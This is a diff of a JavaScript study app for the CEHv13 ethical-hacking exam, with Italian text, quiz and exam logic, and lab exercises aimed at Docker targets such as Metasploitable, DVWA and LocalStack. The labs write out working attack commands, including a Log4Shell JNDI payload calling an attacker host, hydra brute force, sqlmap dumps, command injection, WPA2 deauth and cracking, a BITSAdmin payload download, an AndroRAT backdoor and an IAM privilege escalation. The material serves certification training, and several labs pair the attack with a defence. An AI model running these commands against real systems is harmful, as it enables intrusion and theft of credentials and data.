+{mod:"Sniffing",title:"Lab 1 — MAC flooding & DHCP starvation",obj:"Attacchi di layer 2.",tools:["macof","yersinia"],auto:true,setup:DOCKER,target:"rete cehlab (eth0 del Kali)",
+ steps:[{t:"MAC flooding della rete (riempie la CAM table).",cmd:"macof -i eth0 -n 500",out:"500 frame con MAC/IP casuali inviati sulla rete"},
+  {t:"DHCP starvation: richiede lease con MAC falsi.",cmd:"timeout 8 yersinia dhcp -attack 1 -interface eth0",out:"DISCOVER inviati (in docker non c'e' un DHCP: dimostra il tool)"}]},
+{mod:"Sniffing",title:"Lab 2 — Password sniffing (tcpdump)",obj:"Catturare credenziali in chiaro.",tools:["tcpdump"],auto:true,setup:DOCKER,target:"metasploitable (FTP in chiaro)",
+ steps:[{t:"Avvia la cattura sul traffico FTP (porta 21).",cmd:"tcpdump -i eth0 -A -l port 21 > /tmp/cap.txt &",out:"cattura avviata su eth0"},
+  {t:"Genera un login FTP (vittima simulata).",cmd:"curl -s ftp://metasploitable --user msfadmin:msfadmin -o /dev/null",out:"login FTP eseguito"},
+  {t:"Estrai le credenziali catturate in chiaro.",cmd:"grep -aE 'USER|PASS' /tmp/cap.txt",out:"USER msfadmin / PASS msfadmin"}]},
+{mod:"Sniffing",title:"Lab 3 — Detect ARP poisoning & promiscuous",obj:"Rilevare lo sniffing in rete.",tools:["nmap","arp"],auto:true,setup:DOCKER,target:"rete cehlab",
+ steps:[{t:"Rileva host in modalita promiscua.",cmd:"nmap --script sniffer-detect metasploitable dvwa",out:"report sniffer-detect per host"},
+  {t:"(Difesa) controlla la tabella ARP per MAC duplicati.",cmd:"arp -a",out:"stesso IP con 2 MAC = segnale di ARP poisoning"}]},
+
+/* ===== SOCIAL ENGINEERING ===== */
+{mod:"Social Engineering",title:"Lab 1 — Credential harvest (SET)",obj:"Clonare una pagina di login e catturare credenziali.",tools:["SET"],auto:false,setup:"Kali su rete di lab (vittima consenziente). "+MANUAL_KALI,target:"vittima del lab",
+ steps:[{t:"Avvia SET e scegli Credential Harvester.",cmd:"setoolkit",out:"1) Social-Engineering Attacks"},
+  {t:"Clona il sito e attendi l'input.",cmd:"",out:"credenziali inserite dalla vittima catturate"}]},
+{mod:"Social Engineering",title:"Lab 2 — Detect phishing (Netcraft)",obj:"Riconoscere siti di phishing.",tools:["Netcraft"],auto:false,setup:"Estensione/servizio Netcraft online.",target:"URL sospetto",
+ steps:[{t:"Controlla l'URL su Netcraft.",cmd:"",out:"Rischio phishing, eta dominio, hosting sospetto"}]},
+{mod:"Social Engineering",title:"Lab 3 — Phishing email con ChatGPT (AI)",obj:"Capire come l'AI genera email di phishing (test autorizzato).",tools:["ChatGPT"],auto:false,setup:"Solo entro un incarico autorizzato e nello scope. Scopo didattico/difensivo.",target:"test autorizzato",
+ steps:[{t:"Analizza i tratti di un'email di phishing generata.",cmd:"",out:"urgenza, spoofing mittente, link mascherato"},
+  {t:"Usa gli indicatori per la DIFESA.",cmd:"",out:"Costruisci filtri/awareness: riconoscere i pattern."}]},
+
+/* ===== DOS ===== */
+{mod:"Denial-of-Service",title:"Lab 1 — DDoS (UltraDDOS / botnet)",obj:"Osservare un attacco volumetrico in lab.",tools:["UltraDDOS-v2","HOIC"],auto:false,setup:"SOLO rete di lab isolata contro un TUO target. Mai verso Internet. "+MANUAL_ILAB,target:"server di lab tuo",
+ steps:[{t:"Task1: flood con ISB/UltraDDOS.",cmd:"",out:"target satura CPU/banda, servizio degrada"},
+  {t:"Task2: DDoS da botnet simulata.",cmd:"",out:"traffico da più bot verso la vittima"}]},
+{mod:"Denial-of-Service",title:"Lab 2 — Detect & protect (Anti DDoS Guardian)",obj:"Rilevare e mitigare un DDoS.",tools:["Anti DDoS Guardian"],auto:false,setup:MANUAL_ILAB,target:"server di lab tuo",
+ steps:[{t:"Imposta limiti di connessione per IP.",cmd:"",out:"IP aggressivi limitati/bloccati"},
+  {t:"Osserva la mitigazione durante il flood.",cmd:"",out:"connessioni anomale tagliate"}]},
+
+/* ===== SESSION HIJACKING ===== */
+{mod:"Session Hijacking",title:"Lab 1 — Hijack (Caido) & intercept (Hetty)",obj:"Intercettare e manipolare sessioni HTTP.",tools:["Caido","Hetty"],auto:true,setup:DOCKER,target:"http://dvwa",
+ steps:[{t:"Task1: intercetta il traffico col proxy.",cmd:"",out:"richieste/risposte con cookie di sessione"},
+  {t:"Task2: cattura e riusa il cookie di sessione.",cmd:"",out:"sessione della vittima impersonata"}]},
+{mod:"Session Hijacking",title:"Lab 2 — Detect hijacking (Wireshark)",obj:"Riconoscere segnali di hijacking.",tools:["Wireshark"],auto:false,setup:"Analisi di un pcap o rete di lab.",target:"pcap / rete cehlab",
+ steps:[{t:"Cerca reset TCP e sequenze anomale.",cmd:"tcp.flags.reset==1",out:"RST inattesi, desync delle sequenze"},
+  {t:"Individua cookie riusati da IP diversi.",cmd:"",out:"stesso session id da due sorgenti"}]},
+
+/* ===== EVADING IDS/FIREWALL/HONEYPOT ===== */
+{mod:"Evading IDS/Firewall/Honeypot",title:"Lab 1 — IDS Snort & honeypot Cowrie",obj:"Rilevare intrusioni e attirare attaccanti.",tools:["Snort","Cowrie"],auto:true,setup:FULL,target:"cowrie (honeypot) + Kali (Snort)",
+ steps:[{t:"Task1: Snort in ascolto che rileva uno scan.",cmd:"snort -A console -q -i eth0 2>/dev/null & sleep 1; nmap -sS cowrie; sleep 1",out:"Snort registra ALERT sul traffico di scan"},
+  {t:"Task2: l'honeypot Cowrie cattura i tentativi SSH.",cmd:"ssh -o StrictHostKeyChecking=no -p 2222 root@cowrie",out:"finta shell: Cowrie registra credenziali e comandi (password: qualsiasi)"}]},
+{mod:"Evading IDS/Firewall/Honeypot",title:"Lab 2 — Firewall evasion (BITSAdmin)",obj:"Scaricare un file eludendo il firewall.",tools:["BITSAdmin"],auto:false,setup:MANUAL_ILAB,target:"host Windows del lab",
+ steps:[{t:"Scarica via servizio BITS fidato.",cmd:"bitsadmin /transfer job http://10.10.10.9/p.exe C:\\p.exe",out:"download come attività di sistema (meno sospetto)"}]},
+
+/* ===== HACKING WEB SERVERS ===== */
+{mod:"Hacking Web Servers",title:"Lab 1 — Footprint web server (Netcraft/Telnet/NSE)",obj:"Raccogliere informazioni sul web server.",tools:["Netcraft","Telnet","Nmap NSE"],auto:true,setup:DOCKER,target:"metasploitable / Netcraft online",
+ steps:[{t:"Task1: banner grabbing con Telnet.",cmd:"telnet metasploitable 80",out:"Server: Apache/2.2.8 (Ubuntu)"},
+  {t:"Task2: info con NSE.",cmd:"nmap -p80 --script http-headers,http-enum metasploitable",out:"header Server, /phpinfo.php, /admin"}]},
+{mod:"Hacking Web Servers",title:"Lab 2 — FTP dictionary & Log4j RCE",obj:"Compromettere il web server.",tools:["Hydra","curl","netcat"],auto:true,setup:FULL,target:"metasploitable (FTP) / log4shell:8080",
+ steps:[{t:"Task1: dictionary attack FTP.",cmd:"hydra -l msfadmin -P /usr/share/wordlists/rockyou.txt ftp://metasploitable",out:"login: msfadmin password: msfadmin"},
+  {t:"Task2: avvia un listener per il callback JNDI.",cmd:"nc -lvnp 1389 &",out:"in ascolto su 1389"},
+  {t:"Invia la stringa Log4Shell in un header (CVE-2021-44228).",cmd:"curl http://log4shell:8080 -H 'X-Api-Version: ${jndi:ldap://attacker:1389/a}'",out:"il server vulnerabile si connette ad attacker:1389 -> vulnerabilità confermata"}]},
+{mod:"Hacking Web Servers",title:"Lab 3 — Web server attacks con ShellGPT (AI)",obj:"Generare e validare comandi di attacco web server.",tools:["ShellGPT"],auto:true,setup:META,target:"metasploitable",
+ steps:[{t:"Chiedi comando di enum web server.",cmd:"sgpt \"nmap http enumeration scripts for metasploitable\"",out:"nmap --script http-enum ..."},
+  {t:"Esegui dopo verifica.",cmd:"nmap -p80 --script http-enum metasploitable",out:"path trovati"}]},
+
+/* ===== HACKING WEB APPLICATIONS ===== */
+{mod:"Hacking Web Applications",title:"Lab 1 — Recon + ZAP spider + scan",obj:"Mappare e scansionare un'app web.",tools:["Nmap","OWASP ZAP","SmartScanner"],auto:true,setup:DOCKER,target:"http://juice:3000 (Juice Shop)",
+ steps:[{t:"Task1: recon con Nmap/Telnet.",cmd:"nmap -p80,443 --script http-title metasploitable",out:"titolo e tecnologie"},
+  {t:"Task2: spidering con OWASP ZAP.",cmd:"",out:"endpoint e parametri mappati"},
+  {t:"Task3: scan con SmartScanner (Windows GUI).",cmd:"",out:"alert XSS/SQLi/CSRF"}]},
+{mod:"Hacking Web Applications",title:"Lab 2 — Brute-force (Burp) & RCE",obj:"Attaccare autenticazione ed eseguire codice.",tools:["Burp Suite"],auto:true,setup:DOCKER,target:"http://dvwa",
+ steps:[{t:"Task1: brute force del login con Intruder.",cmd:"",out:"password trovata dalla lunghezza risposta diversa"},
+  {t:"Task2: Command Injection -> RCE.",cmd:"metasploitable; whoami",out:"www-data (comando OS eseguito)"}]},
+{mod:"Hacking Web Applications",title:"Lab 3 — Scan con N-Stalker",obj:"Scansione di sicurezza dell'app web.",tools:["N-Stalker"],auto:false,setup:MANUAL_ILAB,target:"app web del lab",
+ steps:[{t:"Avvia una scansione completa.",cmd:"",out:"report: XSS, header mancanti, file esposti"}]},
+{mod:"Hacking Web Applications",title:"Lab 4 — Web app hacking con ShellGPT (AI)",obj:"Payload e comandi web generati dall'AI.",tools:["ShellGPT"],auto:true,setup:DOCKER,target:"http://dvwa",
+ steps:[{t:"Chiedi payload di test XSS.",cmd:"sgpt \"basic reflected XSS test payloads\"",out:"<script>alert(1)<\/script> ..."},
+  {t:"Prova nello scope autorizzato.",cmd:"",out:"verifica il contesto prima di usarli"}]},
+
+/* ===== SQL INJECTION ===== */
+{mod:"SQL Injection",title:"Lab 1 — SQLi con sqlmap",obj:"Estrarre database via SQL injection.",tools:["sqlmap"],auto:true,setup:DOCKER,target:"http://mutillidae",
+ steps:[{t:"Rileva l'iniezione.",cmd:"sqlmap -u \"http://mutillidae/index.php?page=user-info.php&username=1&password=1&user-info-php-submit-button=View\" --batch",out:"parameter 'username' is injectable"},
+  {t:"Enumera i database.",cmd:"sqlmap -u \"http://mutillidae/index.php?page=user-info.php&username=1\" --batch --dbs",out:"information_schema, nowasp"},
+  {t:"Dump della tabella accounts.",cmd:"sqlmap -u \"http://mutillidae/index.php?page=user-info.php&username=1\" --batch -D nowasp -T accounts --dump",out:"admin | adminpass"}]},
+{mod:"SQL Injection",title:"Lab 2 — Detect SQLi con OWASP ZAP",obj:"Scoprire SQLi con scanner passivo/attivo.",tools:["OWASP ZAP"],auto:true,setup:DOCKER,target:"http://mutillidae",
+ steps:[{t:"Spider + Active Scan.",cmd:"",out:"Alert: SQL Injection su parametro username"}]},
+{mod:"SQL Injection",title:"Lab 3 — SQLi con ShellGPT (AI)",obj:"Payload SQLi generati e validati con l'AI.",tools:["ShellGPT"],auto:true,setup:DOCKER,target:"http://mutillidae",
+ steps:[{t:"Chiedi payload di bypass auth.",cmd:"sgpt \"sql injection auth bypass payloads\"",out:"' OR '1'='1' -- ..."},
+  {t:"Prova nello scope e verifica.",cmd:"",out:"conferma manualmente il comportamento"}]},
+
+/* ===== WIRELESS ===== */
+{mod:"Hacking Wireless",title:"Lab 1 — WPA2 cracking (Aircrack-ng)",obj:"Recuperare la PSK WPA2 dall'handshake.",tools:["aircrack-ng","airodump-ng","aireplay-ng"],auto:false,setup:"HARDWARE: adattatore Wi-Fi USB monitor+injection è un TUO AP di test. Non virtualizzabile.",target:"il TUO AP di test",
+ steps:[{t:"Monitor mode.",cmd:"airmon-ng start wlan0",out:"wlan0mon up"},
+  {t:"Trova AP e canale.",cmd:"airodump-ng wlan0mon",out:"BSSID AA:BB:CC CH6 WPA2 TargetNet"},
+  {t:"Cattura handshake.",cmd:"airodump-ng -c 6 --bssid AA:BB:CC -w cap wlan0mon",out:"attesa handshake"},
+  {t:"Deauth.",cmd:"aireplay-ng --deauth 5 -a AA:BB:CC wlan0mon",out:"WPA handshake captured"},
+  {t:"Crack offline.",cmd:"aircrack-ng cap-01.cap -w rockyou.txt",out:"KEY FOUND! [ MyWifiPass2024 ]"}]},
+
+/* ===== MOBILE ===== */
+{mod:"Hacking Mobile",title:"Lab 1 — Android via ADB (PhoneSploit-Pro)",obj:"Sfruttare ADB esposto.",tools:["PhoneSploit-Pro","adb"],auto:false,setup:"Emulatore Android (Android Studio AVD) con ADB TCP. Vedi Setup Lab.",target:"AVD di test (porta 5555)",
+ steps:[{t:"Connetti via ADB TCP.",cmd:"adb connect 10.10.10.20:5555",out:"connected to 10.10.10.20:5555"},
+  {t:"Shell e dump dati.",cmd:"adb shell; pull /sdcard/DCIM",out:"shell ottenuta, file estratti"}]},
+{mod:"Hacking Mobile",title:"Lab 2 — APK backdoor (AndroRAT)",obj:"Creare un APK malevolo (lab isolato).",tools:["AndroRAT"],auto:false,setup:"Emulatore isolato. Scopo didattico.",target:"AVD di test",
+ steps:[{t:"Genera l'APK trojanizzato.",cmd:"java -jar androrat.jar",out:"backdoor.apk (host, porta)"},
+  {t:"Installa nell'emulatore e prendi controllo.",cmd:"adb install backdoor.apk",out:"sessione RAT: contatti, SMS, posizione"}]},
+{mod:"Hacking Mobile",title:"Lab 3 — Secure Android (AVG)",obj:"Difesa: rilevare app malevole.",tools:["AVG"],auto:false,setup:"Emulatore o dispositivo di test.",target:"AVD di test",
+ steps:[{t:"Scansiona le app installate.",cmd:"",out:"AVG rileva backdoor.apk come malware e la rimuove"}]},
+
+/* ===== IOT / OT ===== */
+{mod:"IoT and OT",title:"Lab 1 — IoT footprinting (Shodan)",obj:"Trovare dispositivi IoT/OT esposti.",tools:["Shodan"],auto:false,setup:"Servizio online shodan.io (account tuo).",target:"ricerche su dispositivi tuoi/di test",
+ steps:[{t:"Cerca dispositivi per prodotto/porta.",cmd:"",out:"telecamere, PLC, router esposti (metadati)"}]},
+{mod:"IoT and OT",title:"Lab 2 — Analisi traffico IoT (Wireshark)",obj:"Analizzare il traffico di un dispositivo IoT.",tools:["Wireshark"],auto:false,setup:"Pcap IoT di esempio o dispositivo su rete di lab.",target:"pcap IoT / rete cehlab",
+ steps:[{t:"Filtra MQTT/CoAP.",cmd:"mqtt || coap",out:"topic MQTT e payload in chiaro"}]},
+{mod:"IoT and OT",title:"Lab 3 — Replay attack sul CAN bus",obj:"Ritrasmettere frame CAN catturati.",tools:["can-utils"],auto:true,setup:DOCKER+"\nNB: richiede il modulo kernel vcan (su WSL2 potrebbe non essere disponibile).",target:"vcan0 nel Kali",
+ steps:[{t:"Crea e attiva una CAN virtuale.",cmd:"modprobe vcan 2>/dev/null; ip link add dev vcan0 type vcan; ip link set up vcan0",out:"vcan0 up (se il kernel ha vcan)"},
+  {t:"Cattura e invia alcuni frame.",cmd:"candump -l vcan0 & sleep 1; cansend vcan0 123#DEADBEEF",out:"frame 123#DEADBEEF nel log candump-*.log"},
+  {t:"Replay dei frame catturati.",cmd:"canplayer -I candump-*.log",out:"frame ritrasmessi -> azione ripetuta"}]},
+
+/* ===== CLOUD ===== */
+{mod:"Cloud Computing",title:"Lab 1 — Azure recon (AADInternals)",obj:"Ricognizione su Azure AD.",tools:["AADInternals"],auto:false,setup:"Tenant Azure di TEST tuo (free). PowerShell.",target:"tuo tenant di test",
+ steps:[{t:"Info sul tenant da un dominio.",cmd:"Get-AADIntTenantID -Domain contoso.com",out:"TenantID, brand, federazione"},
+  {t:"Enumera informazioni pubbliche.",cmd:"Invoke-AADIntReconAsOutsider -DomainName contoso.com",out:"domini, MDI, DesktopSSO"}]},
+{mod:"Cloud Computing",title:"Lab 2 — S3 bucket esposto (AWS CLI)",obj:"Enumerare un bucket S3 mal configurato.",tools:["AWS CLI"],auto:true,setup:CLOUDS,target:"localstack (bucket target-backups)",
+ steps:[{t:"Imposta credenziali fittizie (LocalStack accetta qualsiasi).",cmd:"export AWS_ACCESS_KEY_ID=test AWS_SECRET_ACCESS_KEY=test AWS_DEFAULT_REGION=us-east-1",out:"ambiente pronto"},
+  {t:"Lista il bucket esposto.",cmd:"aws --endpoint-url=http://localstack:4566 s3 ls s3://target-backups",out:"employees.csv  db_backup.sql"},
+  {t:"Scarica un file sensibile.",cmd:"aws --endpoint-url=http://localstack:4566 s3 cp s3://target-backups/employees.csv .",out:"download: employees.csv"},
+  {t:"Difesa: blocca l'accesso pubblico.",cmd:"aws --endpoint-url=http://localstack:4566 s3api put-public-access-block --bucket target-backups --public-access-block-configuration BlockPublicAcls=true",out:"public access bloccato"}]},
+{mod:"Cloud Computing",title:"Lab 3 — IAM privilege escalation",obj:"Scalare privilegi via policy mal configurata.",tools:["AWS CLI"],auto:true,setup:CLOUDS,target:"localstack (utente lowpriv)",
+ steps:[{t:"Imposta le credenziali.",cmd:"export AWS_ACCESS_KEY_ID=test AWS_SECRET_ACCESS_KEY=test AWS_DEFAULT_REGION=us-east-1",out:"pronto"},
+  {t:"Elenca le policy inline dell'utente lowpriv.",cmd:"aws --endpoint-url=http://localstack:4566 iam list-user-policies --user-name lowpriv",out:"self-manage (contiene iam:PutUserPolicy)"},
+  {t:"Abusa di iam:PutUserPolicy per auto-assegnarti admin.",cmd:"aws --endpoint-url=http://localstack:4566 iam put-user-policy --user-name lowpriv --policy-name esc --policy-document '{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}]}'",out:"policy admin applicata"},
+  {t:"Verifica i privilegi ottenuti.",cmd:"aws --endpoint-url=http://localstack:4566 iam list-user-policies --user-name lowpriv",out:"self-manage, esc"}]},
+{mod:"Cloud Computing",title:"Lab 4 — Vuln assessment Docker (Trivy)",obj:"Scansionare un'immagine container.",tools:["Trivy"],auto:true,setup:"Installa Trivy (o usa l'immagine ufficiale).",target:"un'immagine Docker",
+ steps:[{t:"Scansiona un'immagine.",cmd:"trivy image vulnerables/web-dvwa",out:"CVE CRITICAL/HIGH in pacchetti OS e librerie"}]},
+
+/* ===== CRYPTOGRAPHY ===== */
+{mod:"Cryptography",title:"Lab 1 — Hashing (CyberChef) & encryption (CryptoForge)",obj:"Hashing multi-layer e cifratura file/testo.",tools:["CyberChef","CryptoForge"],auto:false,setup:"CyberChef (web) + CryptoForge (Windows). Nessun container.",target:"locale",
+ steps:[{t:"Task1: hashing multi-layer.",cmd:"echo -n secret | md5sum | sha256sum",out:"digest a più livelli"},
+  {t:"Task2: cifra un messaggio con CryptoForge.",cmd:"",out:"testo cifrato (AES) con passphrase"}]},
+{mod:"Cryptography",title:"Lab 2 — Certificati self-signed",obj:"Creare e usare certificati self-signed.",tools:["OpenSSL"],auto:false,setup:"OpenSSL locale.",target:"locale",
+ steps:[{t:"Chiave privata RSA.",cmd:"openssl genrsa -out key.pem 2048",out:"key.pem"},
+  {t:"Certificato self-signed.",cmd:"openssl req -new -x509 -key key.pem -out cert.pem -days 365",out:"cert.pem"}]},
+{mod:"Cryptography",title:"Lab 3 — Disk encryption (VeraCrypt)",obj:"Cifrare dati a riposo.",tools:["VeraCrypt"],auto:false,setup:"VeraCrypt locale.",target:"locale",
+ steps:[{t:"Crea un volume cifrato.",cmd:"",out:"volume AES-XTS creato"},
+  {t:"Monta e usa il volume.",cmd:"",out:"dati accessibili solo con la password"}]},
+{mod:"Cryptography",title:"Lab 4 — Crypto con ShellGPT (AI)",obj:"Comandi crittografici generati dall'AI.",tools:["ShellGPT"],auto:false,setup:MANUAL_KALI,target:"locale",
+ steps:[{t:"Chiedi un comando OpenSSL.",cmd:"sgpt \"openssl command to AES-256 encrypt a file with a password\"",out:"openssl enc -aes-256-cbc -in f -out f.enc"},
+  {t:"Verifica ed esegui.",cmd:"openssl enc -aes-256-cbc -pbkdf2 -in f -out f.enc",out:"file cifrato"}]}
+];
+
+/* ========================= STATE ========================= */
+const LS="ceh_trainer_v2";
+let store=JSON.parse(localStorage.getItem(LS)||"{}");
+store.seen=store.seen||0; store.correct=store.correct||0;
+function save(){localStorage.setItem(LS,JSON.stringify(store));refreshStat();}
+function refreshStat(){
+  document.getElementById('poolTag').textContent=BANK.length+" domande";
+  const pct=store.seen?Math.round(store.correct/store.seen*100):0;
+  document.getElementById('statTag').textContent="Lifetime: "+store.correct+"/"+store.seen+" ("+pct+"%)";
+}
+const app=document.getElementById('app');
+function setNav(id){['nHome','nQuiz','nExam','nLab','nSetup'].forEach(n=>document.getElementById(n).classList.remove('active'));if(id)document.getElementById(id).classList.add('active');}
+function go(v,a){({home,drillMenu,examMenu,labs,setup}[v]||(()=>{}))(a); if(v==='lab')labView(a); if(v==='drill')drill(a); if(v==='exam')startExam(a);}
+
+/* ---- Home ---- */
+function home(){
+  setNav('nHome');
+  const pct=store.seen?Math.round(store.correct/store.seen*100):0;
+  app.innerHTML=`
+  <div class="card"><h2 style="margin-top:0">Benvenuto 👋</h2>
+    <p class="mut">Preparazione <b>CEHv13 (AI)</b>. Banca di <b>${BANK.length}</b> domande in stile esame su ${MODULES.length} aree (spiegazioni in italiano), più ${LABS.length} laboratori eseguibili (al buio o guidati).</p>
+    <div class="row">
+      <button class="pri" onclick="go('drillMenu')">🎯 Drill (allenamento)</button>
+      <button onclick="go('examMenu')">⏱️ Esame (125)</button>
+      <button onclick="go('labs')">🧪 Laboratori</button>
+    </div>
+  </div>
+  <div class="card"><div class="row"><b>Progressi (lifetime)</b><span class="spacer"></span><span class="mut">${store.correct}/${store.seen} corrette (${pct}%)</span></div>
+    <div class="bar"><i style="width:${pct}%"></i></div>
+    <button onclick="if(confirm('Azzerare i progressi?')){store.seen=0;store.correct=0;save();home();}">↺ Azzera progressi</button>
+  </div>
+  <div class="card mut" style="font-size:13px">Contenuti originali allineati ai domini CEHv13: nessuna domanda d'esame reale (copyright EC-Council). Soglia tipica ≈ 70% su 125 domande in 4 ore.</div>`;
+}
+
+/* ---- Drill ---- */
+function drillMenu(){
+  setNav('nQuiz');
+  const cards=MODULES.map(m=>{const n=BANK.filter(q=>q.m===m).length;
+    return `<div class="card mod" onclick="go('drill','${m}')"><h3>${m}</h3><div class="meta">${n} domande</div></div>`;}).join("");
+  app.innerHTML=`<h2>Drill — allenamento a ciclo</h2>
+    <p class="mut">Domande casuali infinite con feedback immediato. Scegli un'area o tutte.</p>
+    <div class="row" style="margin-bottom:14px"><button class="pri" onclick="go('drill','__ALL__')">🎲 Tutte le aree</button></div>
+    <div class="grid">${cards}</div>`;
+}
+let D={m:"",q:null,answered:false};
+function drill(m){
+  if(m) D.m=m; setNav('nQuiz');
+  const pool=D.m==='__ALL__'?BANK:BANK.filter(q=>q.m===D.m);
+  D.q=pool[Math.floor(Math.random()*pool.length)]; D.answered=false;
+  const q=D.q;
+  app.innerHTML=`<div class="row"><a class="link" onclick="go('drillMenu')">← Aree</a><span class="spacer"></span><span class="pill">${q.m}</span></div>
+   <div class="card">
+     <div style="font-weight:600;font-size:16px;margin-bottom:12px">${q.q}</div>
+     <div id="opts">${q.o.map((o,k)=>`<button class="opt" data-k="${k}" onclick="dAns(${k})"><span class="k">${String.fromCharCode(65+k)}</span>${o}</button>`).join("")}</div>
+     <div id="expl"></div>
+     <div class="row" style="margin-top:14px"><span class="spacer"></span><button class="pri" onclick="drill()">Prossima →</button></div>
+   </div>`;
+}
+function dAns(k){
+  if(D.answered)return; D.answered=true;
+  const q=D.q; store.seen++; if(k===q.a)store.correct++; save();
+  [...document.querySelectorAll('#opts .opt')].forEach(b=>{b.onclick=null;const i=+b.dataset.k;
+    if(i===q.a)b.classList.add('correct'); if(i===k&&k!==q.a)b.classList.add('wrong');});
+  document.getElementById('expl').innerHTML=`<div class="expl"><b>${k===q.a?'✅ Corretto':'❌ Errato'}</b> — Risposta: <b>${String.fromCharCode(65+q.a)}</b><br>${q.e}</div>`;
+}
+
+/* ---- Exam ---- */
+function examMenu(){
+  setNav('nExam');
+  app.innerHTML=`<h2>Simulazione esame</h2>
+   <div class="card">
+     <p class="mut">Esame reale: 125 domande, 4 ore, soglia ≈ 70%. Le risposte non vengono svelate finché non consegni.</p>
+     <div class="row">Numero domande: <input class="num" id="exN" type="number" value="125" min="10" max="${BANK.length}"> / ${BANK.length}
+       <button class="pri" onclick="go('exam',Math.max(10,Math.min(${BANK.length},+document.getElementById('exN').value||125)))">Inizia</button></div>
+   </div>`;
+}
+let EX=null;
+function startExam(n){
+  setNav('nExam'); n=n||125;
+  EX={q:shuffle(BANK).slice(0,n),i:0,ans:{},start:Date.now()};
+  renderExam();
+}
+function renderExam(){
+  const item=EX.q[EX.i];
+  app.innerHTML=`<div class="row"><span class="pill">ESAME</span><span class="spacer"></span><span class="mut">Risposte: ${Object.keys(EX.ans).length}/${EX.q.length}</span></div>
+   <div class="card"><div class="q-head"><span>Domanda ${EX.i+1} / ${EX.q.length}</span><span>${item.m}</span></div>
+     <div style="font-weight:600;font-size:16px;margin-bottom:12px">${item.q}</div>
+     <div>${item.o.map((o,k)=>`<button class="opt ${EX.ans[EX.i]===k?'sel':''}" onclick="EX.ans[${EX.i}]=${k};renderExam()"><span class="k">${String.fromCharCode(65+k)}</span>${o}</button>`).join("")}</div>
+     <div class="row" style="margin-top:14px">
+       <button onclick="if(EX.i>0){EX.i--;renderExam()}" ${EX.i===0?'disabled':''}>←</button>
+       <button onclick="if(EX.i<EX.q.length-1){EX.i++;renderExam()}" ${EX.i===EX.q.length-1?'disabled':''}>→</button>
+       <span class="spacer"></span><button class="pri" onclick="examFinish()">Consegna e correggi</button>
+     </div></div>`;
+}
+function examFinish(){
+  let ok=0;const rows=EX.q.map((q,idx)=>{const p=EX.ans[idx];const good=p===q.a;if(good)ok++;
+    return `<div class="step"><div><b>${idx+1}.</b> ${q.q}</div>
+      <div style="margin-top:6px;font-size:13.5px"><span style="color:${good?'var(--ok)':'var(--bad)'}">Tua: ${p==null?'—':String.fromCharCode(65+p)}</span> · Corretta: <b>${String.fromCharCode(65+q.a)}</b></div>
+      <div class="expl" style="margin-top:8px">${q.e}</div></div>`;}).join("");
+  const pct=Math.round(ok/EX.q.length*100), mins=Math.round((Date.now()-EX.start)/60000);
+  store.seen+=EX.q.length; store.correct+=ok; save();
+  app.innerHTML=`<div class="card" style="text-align:center"><h2>Risultato</h2>
+     <div class="big" style="color:${pct>=70?'var(--ok)':'var(--bad)'}">${pct}%</div>
+     <p class="mut">${ok}/${EX.q.length} corrette · ~${mins} min · soglia ≈ 70% ${pct>=70?'→ PASS ✅':'→ sotto soglia'}</p>
+     <button class="pri" onclick="go('examMenu')">↻ Nuovo esame</button></div>
+   <h3>Revisione</h3>${rows}`;
+}
+
+/* ---- Labs ---- */
+const LABMODS=[...new Set(LABS.map(l=>l.mod))];
+function labs(){
+  setNav('nLab');
+  const cards=LABMODS.map(m=>{const items=LABS.filter(l=>l.mod===m);const auto=items.filter(l=>l.auto).length;
+    return `<div class="card mod" onclick="labMod(${JSON.stringify(m)})"><h3>${m}</h3>
+      <div class="meta">${items.length} lab · ${auto} 🟢 Docker</div></div>`;}).join("");
+  app.innerHTML=`<h2>Laboratori — ${LABS.length} lab su ${LABMODS.length} moduli</h2>
+    <p class="mut">Scegli un modulo, poi un lab. In ogni lab scegli <b>Al buio</b> o <b>Con guida</b>; il comando di setup è pronto da copiare. I comandi sono <b>reali</b>: 🟢 = parte con <code>.\\lab.ps1 up</code> (container) · 🟠 = richiede VM/emulatore/cloud/hardware (vedi Setup Lab). Prima volta: avvia da <b>Setup Lab</b>.</p>
+    <div class="grid">${cards}</div>`;
+}
+function labMod(m){
+  setNav('nLab');
+  const items=LABS.map((l,i)=>({l,i})).filter(x=>x.l.mod===m);
+  const cards=items.map(({l,i})=>`<div class="card mod" onclick="labView(${i})">
+     <h3>${l.title}</h3><div class="meta">${l.steps.length} step · ${l.auto?'🟢 Docker':'🟠 manuale'}</div>
+     <div class="meta" style="margin-top:6px">${l.obj}</div></div>`).join("");
+  app.innerHTML=`<div class="row"><a class="link" onclick="go('labs')">← Moduli</a><span class="spacer"></span><span class="pill">${m}</span></div>
+    <h2>${m}</h2><div class="grid">${cards}</div>`;
+}
+let LB={i:0,mode:"guide"};
+function labView(i){
+  if(i!=null)LB.i=i; setNav('nLab');
+  const l=LABS[LB.i];
+  const stop=l.auto?".\\lab.ps1 down":"";
+  const blind = LB.mode==='blind';
+  const body = blind
+    ? `<div class="card"><b>🔦 Modalità al buio</b>
+         <p class="mut">Nessuna guida: raggiungi l'obiettivo da solo. Gli step e i comandi restano nascosti finché non li riveli.</p>
+         <ol class="mut">${l.steps.map(s=>`<li>${s.t}</li>`).join("")}</ol>
+         <button onclick="LB.mode='guide';labView()">📖 Mostra la guida</button>
+       </div>`
+    : l.steps.map((s,k)=>{const has=s.cmd&&s.cmd.length;
+        return `<div class="step"><h4><span class="num">${k+1}.</span>${s.t}</h4>
+          ${has?`<input class="cmd" id="c${k}" placeholder="scrivi il comando e premi Invio" onkeydown="if(event.key==='Enter')chk(${k})">
+             <div class="row" style="margin-top:6px"><button onclick="chk(${k})">Verifica</button><button onclick="rev(${k})">Mostra soluzione</button></div>`:''}
+          <div id="r${k}"></div></div>`;}).join("");
+  app.innerHTML=`<div class="row"><a class="link" onclick="labMod(${JSON.stringify(l.mod)})">← ${l.mod}</a><span class="spacer"></span><span class="pill">${l.mod}</span></div>
+   <div class="card"><h2 style="margin-top:0">${l.title}</h2>
+     <p class="mut"><b>Obiettivo:</b> ${l.obj}</p>
+     <div class="mut">Strumenti: ${l.tools.map(t=>`<span class="pill">${t}</span>`).join(' ')}</div>
+     <div class="expl" style="margin-top:12px">
+       <b>${l.auto?'🟢 Setup automatico':'🟠 Setup manuale'}</b> — Target: <code>${l.target}</code>
+       <div class="term" style="margin-top:8px"><span class="c">${l.setup}</span></div>
